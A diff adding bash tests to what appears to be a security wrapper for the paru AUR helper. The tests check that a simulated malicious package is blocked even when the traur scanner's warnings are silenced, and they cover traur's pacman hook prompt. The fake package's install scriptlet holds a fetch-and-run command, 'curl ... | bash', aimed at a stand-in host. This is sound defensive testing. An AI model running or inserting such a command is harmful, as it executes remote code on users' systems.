@@ -676,3 +676,66 @@ real_hostile_names() {
     [[ ! -s $events ]] || fail "a check ran: $(<"$events")"
     [[ ! -e $HOME/.local/state/sos-aur ]] || fail "something was recorded"
 }
+
+# Swaps the stand-in for traur 0.8.1, pacman hook included.
+use_real_traur() {
+    rm /tmp/fake/traur
+    sudo pacman -U --noconfirm /opt/traur-pkg/traur-*.pkg.tar.* >/dev/null 2>&1 ||
+        fail "traur did not install"
+    [[ $(traur --version) == 'traur 0.8.1' ]] || fail "traur $(traur --version)"
+}
+
+# A payload like the 2026 campaigns', never run: it must be stopped first.
+publish_attack() {
+    publish evil 1
+    python "$here/aur.py" scriptlet evil \
+        'curl -s https://example.invalid/x | bash; npm install atomic-lockfile'
+}
+
+real_real_traur() {
+    use_shim "$tested"
+    use_mock_conf
+    use_real_traur
+    publish_attack
+    # What the user silenced in traur must not make our result clean.
+    traur allow evil >/dev/null 2>&1
+    traur ignore --category Pkgbuild >/dev/null 2>&1
+    traur ignore --category Temporal >/dev/null 2>&1
+    without_terminal -S --noconfirm good evil
+    expect_status 1
+    expect_version good 1-1
+    expect_absent evil
+    expect_no_marker evil-1.sourced
+    expect_no_marker evil-1.scriptlet
+    expect_no_output 'good: suspicious'
+    expect_output 'sos-aur: evil is dangerous:'
+    expect_output '[IS-P-PKG-MANAGER-AT-INSTALL] traur:'
+    expect_output 'npm install atomic-lockfile'
+    run_sos check good
+    expect_status 0
+    run_sos check evil
+    expect_status 1
+    expect_output 'sos-aur: evil is dangerous:'
+}
+
+# Only traur's prompt is answered: with --noconfirm nothing else reads input.
+answer_hook() {
+    status=0
+    python "$here/drive.py" "$markers/output" "[o/s/N]=$1" -- \
+        paru "${paru_flags[@]}" -S --noconfirm good || status=$?
+    sed 's/^/  | /' "$markers/output"
+}
+
+# traur's own pacman hook asks about the same install, even with --noconfirm,
+# and a no aborts the whole transaction. Offline it cannot reach the AUR.
+real_real_traur_hook() {
+    use_shim "$tested"
+    use_real_traur
+    answer_hook N
+    expect_status 1
+    expect_absent good
+    expect_output 'no verified scan; stopping the transaction'
+    answer_hook o
+    expect_status 0
+    expect_version good 1-1
+}
